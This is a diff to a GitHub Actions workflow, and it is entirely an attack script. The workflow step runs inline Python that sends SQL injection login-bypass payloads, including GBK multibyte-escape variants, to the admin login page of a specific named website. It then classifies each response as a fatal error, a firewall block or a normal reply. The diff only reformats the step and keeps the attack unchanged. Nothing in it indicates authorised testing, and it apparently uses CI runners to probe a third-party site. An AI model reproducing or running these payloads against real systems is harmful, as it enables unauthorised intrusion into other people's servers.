@@ -5,12 +5,13 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4
-      - run: python3 - <<'PY'
-import requests
-B='https://mining.aipopo.click/admin/login.php'
-ps=[b'username=admin%27%7c%7c1%23&password%5B%5D=x', b'username=admin%bf%27%7c%7c1%23&password%5B%5D=x', b'username=admin%bf%27--+-&password%5B%5D=x', b'username=admin%bf%27+OR+1%23&password%5B%5D=x']
-for p in ps:
- r=requests.post(B,data=p,headers={'Content-Type':'application/x-www-form-urlencoded'},timeout=15)
- print('SQLI',p,r.status_code,len(r.content),'FATAL' if 'Fatal error' in r.text else ('WAF' if '网站防火墙' in r.text else 'NORMAL'),flush=True)
-PY
+      - name: sqli
+        run: |
+          python3 - <<'PY'
+          import requests
+          B='https://mining.aipopo.click/admin/login.php'
+          ps=[b'username=admin%27%7c%7c1%23&password%5B%5D=x', b'username=admin%bf%27%7c%7c1%23&password%5B%5D=x', b'username=admin%bf%27--+-&password%5B%5D=x', b'username=admin%bf%27+OR+1%23&password%5B%5D=x']
+          for p in ps:
+              r=requests.post(B,data=p,headers={'Content-Type':'application/x-www-form-urlencoded'},timeout=15)
+              print('SQLI',p,r.status_code,len(r.content),'FATAL' if 'Fatal error' in r.text else ('WAF' if '网站防火墙' in r.text else 'NORMAL'),flush=True)
+          PY
